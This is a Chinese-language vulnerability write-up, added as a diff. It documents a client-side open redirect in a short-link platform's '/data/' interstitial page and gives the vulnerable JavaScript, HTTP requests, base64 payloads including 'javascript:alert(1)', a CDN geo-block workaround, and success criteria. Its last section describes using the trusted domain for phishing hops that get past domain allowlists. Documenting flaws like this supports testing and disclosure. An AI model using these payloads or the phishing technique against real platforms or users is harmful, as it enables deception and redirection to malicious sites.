@@ -1,0 +1,69 @@
+## 结论
+
+`https://<shortlink-host>/data/?id=<base64(target)>` 是短链平台的「站点安全检测」中转页，
+页面自身不校验跳转目标，任意目标都会原样 `location.replace`，构成客户端开放重定向。
+
+## 前置条件
+
+1. 能穿 CDN 门禁：国内家庭带宽对 `/data/` 返回边缘 403，需境外出口或白名单线路；
+   最省事的取证口是 `https://r.jina.ai/https://<host>/data/?id=...`（Google Cloud 出口）。
+2. 目标站点对外暴露 `/data/` 中转页（形如 `<随机子域>.<brand>/data/`，短链/分发域常见）。
+3. 浏览器需点击页面上的「点击继续访问」，没有自动跳转。
+
+## 原语（页面源码，逐行核对）
+
+```js
+const urlParams = new URLSearchParams(window.location.search);
+const encodedUrl = urlParams.get('id');
+if (encodedUrl) {
+  const decodedUrl = atob(encodedUrl);
+  location.replace(decodedUrl);
+}
+```
+
+只看 base64 解码结果，无 `new URL()`、无 origin 比对、无白名单，服务端也只回同一份静态 HTML（无 302）。
+
+## 请求
+
+基线（只证明页面可达，`/data/` 无参数不跳）：
+
+```http
+GET /data/ HTTP/1.1
+Host: <shortlink-host>
+User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/130.0.0.0 Safari/537.36
+```
+
+→ 200、`Content-Type: text/html`、22635 字节，body 含上述 atob 片段。
+
+载荷三连（`printf '%s' '<target>' | base64 -w0`，再 URL 编码 `+` `/` `=`）：
+
+| 目标 | id 参数 | 预期 |
+|---|---|---|
+| `http://zzq.example` | `aHR0cDovL3p6cS5leGFtcGxl` | 跳外部域 |
+| `//example.com` | `Ly9leGFtcGxlLmNvbQ==` | 协议相对，继承 https |
+| `javascript:alert(1)` | `amF2YXNjcmlwdDphbGVydCgxKQ==` | 伪协议（多数浏览器不执行，但 location 被改写） |
+
+```http
+GET /data/?id=aHR0cHM6Ly9leGFtcGxlLmNvbQ== HTTP/1.1
+Host: <shortlink-host>
+User-Agent: <Chrome UA>
+```
+
+服务端响应恒为同一页面（尺寸不变），与 id 内容无关 —— 这就是「无服务端校验」的对照证据。
+点击按钮后地址栏应变成 `https://example.com`。
+
+## 判据
+
+- 成立：三个载荷都落到同一 HTML，点击后地址栏变外域；服务端对任意 id 回同一 6608/22635 静态体。
+- 不成立：出现 302 且 Location 固定（说明是服务端跳）、或 `id` 被 302 到站内白名单页。
+
+## 失败原因
+
+- 直接从国内出口打 → 403 边缘页，看不到 atob 片段，误判「不存在」。
+- 期望自动跳转 → 必须点按钮。
+- base64 未 URL 编码，`+` 变空格、`=` 被截 → atob 抛异常，停在原页。
+
+## 影响与用法
+
+拿平台受信域名做钓鱼落地/跳板（短信、二维码里包一层平台链），绕过只认域名的白名单收信端；
+`javascript:` 载荷在受控渲染场景下可当轻量 XSS 面。
